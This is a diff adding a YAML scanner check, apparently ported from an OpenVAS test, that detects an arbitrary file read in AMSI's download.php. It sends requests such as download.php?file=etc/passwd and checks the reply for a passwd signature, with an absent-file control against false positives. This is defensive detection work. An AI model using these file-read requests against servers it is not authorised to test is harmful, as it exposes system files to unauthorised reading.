@@ -1,0 +1,135 @@
+# AMSI download.php arbitrary file read (no CVE)
+#
+# download.php of AMSI (Agile Moodle/Web Student Information, versions up to 3.20.47 build 37) reads the file named by
+# its file parameter with no check, so any file readable by the web server account is returned.
+#
+# Detection (QoD 75, read-only), under the web root, /amsi and /AMSI: download.php must answer 200, then
+# download.php?file=etc/passwd (and file=/etc/passwd) must return the passwd signature (root:x:0:0). Control: the same
+# request for a random absent file name must not return a signature, so servers that return the same content for every
+# request are not reported (fail-closed).
+#
+# Ported from OpenVAS/Greenbone NVT 2015/gb_amsi_file_param_dir_traversal_vuln.nasl (GPL-2.0-only)
+# (the NVT body is the source of this check); improvement: absent-file control (the reference check also needs the
+# AMSI system accounts in the file, which this check does not require).
+uid: f9c08a54-6931-4db4-9919-18d788d97de4
+name: "AMSI download.php file parameter arbitrary file read"
+description: |
+  download.php of AMSI 3.20.47 build 37 and earlier does not restrict its file parameter, which lets an attacker read any
+  file the web server account can read.
+
+  This check requests download.php under the web root, /amsi and /AMSI, then the same script with file=etc/passwd (and
+  file=/etc/passwd), and reports the site when the reply carries the content of /etc/passwd. A request for a random
+  absent file name must not return a passwd signature. The requests only read.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [amsi, moodle, php, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/"
+  # OpenVAS/Greenbone NASL 2015/gb_amsi_file_param_dir_traversal_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "nx" + rand_hex(5) }
+    store_as: g
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/amsi", "/AMSI"]
+
+  - id: init-rel
+    action: set_var
+    var_name: rel
+    var_value: {status: 0, body: ""}
+
+  - id: init-abs
+    action: set_var
+    var_name: abs
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: page
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/download.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: page
+
+  - id: rel
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/download.php?file=etc/passwd"
+    condition: "page.status == 200"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: rel
+
+  - id: abs
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/download.php?file=/etc/passwd"
+    condition: "page.status == 200"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: abs
+
+  - id: gate
+    action: script
+    code: |
+      let b = |r| if type_of(r.body) == "string" { r.body } else { "" };
+      #{ ok: (rel.status == 200 && ereg("root:.*:0:[01]:", b.call(rel))) || (abs.status == 200 && ereg("root:.*:0:[01]:", b.call(abs))) }
+    store_as: m
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/download.php?file=etc/{{g.ctl}}"
+    condition: "m.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: m.ok && ctl.status > 0 && !ereg("root:.*:0:[01]:", b) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "AMSI download.php arbitrary file read"
+        description: "download.php?file=etc/passwd returned the content of /etc/passwd, while the same request for a random absent file did not."
+        remediation: "Update AMSI to a release that restricts the file parameter of download.php, or remove the script."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/download.php?file=etc/passwd on port {{port}} returned a passwd file; a random absent file did not"
+      stop: true
